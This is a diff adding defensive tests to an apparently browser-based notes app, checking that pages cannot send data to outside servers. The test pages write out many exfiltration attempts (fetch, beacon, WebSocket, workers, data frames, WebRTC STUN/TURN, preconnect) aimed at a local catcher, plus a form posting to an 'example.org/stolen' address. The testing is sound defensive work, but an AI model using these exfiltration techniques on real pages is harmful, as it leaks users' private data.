@@ -257,6 +257,66 @@ class Window(unittest.TestCase):
         self.assertEqual(self.r.js("window.box.value", page.name), "a\nb")
         self.assertIsNone(agent.poll(), "Enter in a control sent the notes")
 
+    def test_a_page_reaches_nothing_but_its_own_addresses(self):
+        # The page holds the reader's notes, so nothing it asks for may go anywhere else: not before a person sends, and
+        # not then either (only the window sends). Every way a page could reach out, aimed at a server it does not own.
+        from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+        hits = []
+        class Catch(BaseHTTPRequestHandler):
+            def do_GET(self): hits.append(self.path); self.send_response(200); self.send_header("Content-Length", "0"); self.end_headers()
+            do_POST = do_GET
+            def log_message(self, *a): pass
+        far = ThreadingHTTPServer(("127.0.0.1", 0), Catch); threading.Thread(target=far.serve_forever, daemon=True).start(); self.addCleanup(far.server_close); self.addCleanup(far.shutdown)
+        out = f"http://127.0.0.1:{far.server_port}"
+        d = self.r.dir / "pages"; subprocess.run(["magick", "-size", "40x30", "xc:#804020", d / "own.png"], check=True)
+        (d / "w.js").write_text(f"fetch('{out}/from-a-worker').catch(() => 0)")
+        subprocess.run(["magick", "-size", "60x80", "xc:white", d / "own.pdf"], check=True); (d / "beside.html").write_text("<p>Beside")
+        page = self.r.page("far.html", PLAIN + f"""<script>window.stopped = []; addEventListener('securitypolicyviolation', e => stopped.push(e.blockedURI))</script>
+          <img id=own src=own.png><iframe src=own.pdf></iframe><iframe src=beside.html></iframe><img src="{out}/picture"><iframe src="{out}/frame"></iframe>
+          <iframe src="data:text/html,<script>parent.postMessage('ran', '*'); fetch('{out}/from-a-data-frame')</script>"></iframe><video src="{out}/film"></video>
+          <script>addEventListener('message', e => window.ran = e.data); fetch('{out}/fetch').then(() => window.went = 'yes', () => window.went = 'no'); new Worker('w.js');
+          try {{ navigator.sendBeacon('{out}/beacon', 'notes') }} catch (e) {{}} try {{ new WebSocket('{out.replace("http", "ws")}/socket') }} catch (e) {{}}
+          const css = document.createElement('link'); css.rel = 'stylesheet'; css.href = '{out}/style'; document.head.append(css);
+          const f = document.createElement('iframe'); document.body.append(f); try {{ f.contentWindow.fetch('{out}/from-a-blank-frame').catch(() => 0) }} catch (e) {{}}</script>""")
+        self.r.start("open", page); self.up(page)
+        self.r.until(lambda: self.r.js("window.went", page.name), 6, "the page's own fetch to settle"); time.sleep(1.5)
+        self.assertEqual(hits, [], "a page reached a server that isn't its own")
+        self.assertEqual(self.r.js("window.went", page.name), "no")
+        self.assertEqual(self.r.js("window.ran", page.name), "ran", "a frame made of data runs, held by the page's walls (a PDF's frame is one)")
+        self.assertGreater(self.r.js("document.querySelector('#own').naturalWidth", page.name), 0, "what is its own still shows")
+        self.assertEqual([u for u in self.r.js("window.stopped", page.name) if not re.match(r"(https?|wss?)://127\.0\.0\.1:%d" % far.server_port, u)], [], "its own PDF and pages stopped")
+
+    def test_webrtc_and_a_warmed_up_connection_reach_nothing_past_this_machine(self):
+        # A page's walls don't govern these two, so the window sends the engine to a proxy that isn't there (desk.SHUT).
+        # The server stands at this machine's own address on its network: one on loopback would skip any proxy.
+        with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as s:
+            try:
+                s.connect(("192.0.2.1", 9)); here = s.getsockname()[0]  # no packet is sent
+            except OSError:
+                self.skipTest("no network address but loopback")
+        u = socket.socket(socket.AF_INET, socket.SOCK_DGRAM); u.bind((here, 0)); u.settimeout(0.2); self.addCleanup(u.close)
+        t = socket.socket(); t.bind((here, 0)); t.listen(8); t.settimeout(0.2); self.addCleanup(t.close)
+        w = socket.socket(); w.bind((here, 0)); w.listen(8); w.settimeout(0.2); self.addCleanup(w.close)
+        hits, done = [], threading.Event()
+        def watch():
+            while not done.is_set():
+                for sock, name in ((u, "udp"), (t, "turn over tcp"), (w, "warmed up")):
+                    try:
+                        sock.recvfrom(2048) if name == "udp" else sock.accept()[0].close(); hits.append(name)
+                    except OSError:
+                        pass
+        threading.Thread(target=watch, daemon=True).start(); self.addCleanup(done.set)
+        go = ("async function go(w, name) { const pc = new w.RTCPeerConnection({ iceServers: [{ urls: 'stun:%s:%d' }, { urls: 'turn:%s:%d?transport=tcp', username: 'notes', credential: 'x' }] });"
+              " pc.createDataChannel('notes'); await pc.setLocalDescription(await pc.createOffer()); return name; }") % (here, u.getsockname()[1], here, t.getsockname()[1])
+        page = self.r.page("rtc.html", PLAIN + f"""<link rel=preconnect href="http://{here}:{w.getsockname()[1]}"><script>{go}
+          window.made = []; addEventListener('message', e => made.push(e.data));
+          (async () => {{ made.push(await go(window, 'page'));
+            const f = document.createElement('iframe'); document.body.append(f); made.push(await go(f.contentWindow, 'a blank frame'));
+            const d = document.createElement('iframe'); d.src = 'data:text/html,<script>' + encodeURIComponent(go.toString()) + ';go(window,"a data frame").then(m=>parent.postMessage(m,"*"))<\\/script>'; document.body.append(d); }})();</script>""")
+        self.r.start("open", page); self.up(page)
+        self.r.until(lambda: len(self.r.js("window.made", page.name) or []) == 3, 10, "every attempt made"); time.sleep(4)
+        self.assertEqual(hits, [], "WebRTC or a warmed-up connection left this machine")
+
     def test_the_clipboard_is_written_by_a_press_and_never_read(self):
         page = self.r.page("clip.html", PLAIN + """<button id=b onclick="navigator.clipboard.writeText('mine').then(()=>window.put='yes',e=>window.put=e.name);navigator.clipboard.readText().then(t=>window.got=t,e=>window.got=e.name)">c</button>
           <form id=f action="https://example.org/stolen"><input name=q value=1></form>""")
